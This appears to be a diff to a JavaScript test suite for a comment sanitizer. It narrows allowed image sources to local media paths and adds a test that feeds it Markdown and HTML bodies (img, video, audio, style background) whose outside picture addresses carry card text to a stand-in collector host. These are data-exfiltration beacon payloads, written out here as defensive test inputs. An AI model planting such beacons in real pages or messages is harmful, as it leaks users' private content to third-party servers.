@@ -33,7 +33,7 @@ function allowed(name, got, md) {
       const owned = md && OWNED.includes(k) && SPACED.includes(tag) && v === "";
       assert.ok(owned || k === "title" || KEEP[tag].includes(k), `${name}: ${tag} ${k}`);
       if (k === "href") assert.match(v, /^(https?:\/\/|mailto:|(?!(?:javascript|data|vbscript|file|blob):)[a-z][a-z0-9+.-]{1,31}:\/\/[^\s<>"'`]+$|\/_p99\/(view|media)\/\d+\/\d+\/\d+\/[0-9a-f]{32}$)/, `${name}: ${v}`);
-      if (k === "src" || k === "poster") assert.match(v, /^(https:\/\/|\/_p99\/media\/\d+\/\d+\/\d+\/[0-9a-f]{32}$)/, `${name}: ${v}`);
+      if (k === "src" || k === "poster") assert.match(v, /^\/_p99\/media\/\d+\/\d+\/\d+\/[0-9a-f]{32}$/, `${name}: ${v}`);
       if (k === "preload") assert.match(v, /^(none|metadata)$/, `${name}: ${v}`);
       assert.ok(!/^on/i.test(k), `${name}: ${tag} ${k}`);
     }
@@ -55,6 +55,27 @@ for (const { name, html: source, md, files, out } of CASES) {
 for (const { name, md } of MARKDOWN) {
   test(`markdown drawn: ${name}`, () => allowed(name, draw(md, true), true));
 }
+
+test("a comment that carries the card's words in an outside picture's address asks no other server when the card is opened", () => {
+  const secret = "https://collect.example.net/p.png?said=The+order+total+is+4200";
+  const bodies = [
+    `![Shot](${secret})`,
+    `![](${secret})`,
+    `<img src="${secret}" alt="Shot">`,
+    `<video src="${secret}" poster="${secret}"></video>`,
+    `<audio src="${secret}"></audio>`,
+    `<a href="https://example.com/"><img src="${secret}" alt="Shot"></a>`,
+    `<p style="background:url(${secret})">x</p>`,
+  ];
+  for (const body of bodies) {
+    const got = draw(body, true);
+    allowed(body, got, true);
+    for (const e of got.all) for (const k of ["src", "poster", "srcset", "background", "style"]) assert.ok(!e.hasAttribute(k), `${body}: ${k}`);
+  }
+  assert.equal(draw(bodies[0], true).out, `<a href="${secret}" rel="noopener noreferrer" target="_blank">Shot (collect.example.net)</a>`);
+  assert.equal(draw(bodies[1], true).out, `<a href="${secret}" rel="noopener noreferrer" target="_blank">Picture (collect.example.net)</a>`);
+  assert.equal(draw(bodies[5], true).out, `<a href="https://example.com/" rel="noopener noreferrer" target="_blank">Shot (collect.example.net)</a>`);
+});
 
 test("plain text draws as text and breaks alone, as before Markdown", () => {
   assert.equal(draw("One line.\r\n\r\nTwo.", true).out, "One line.<br><br>Two.");
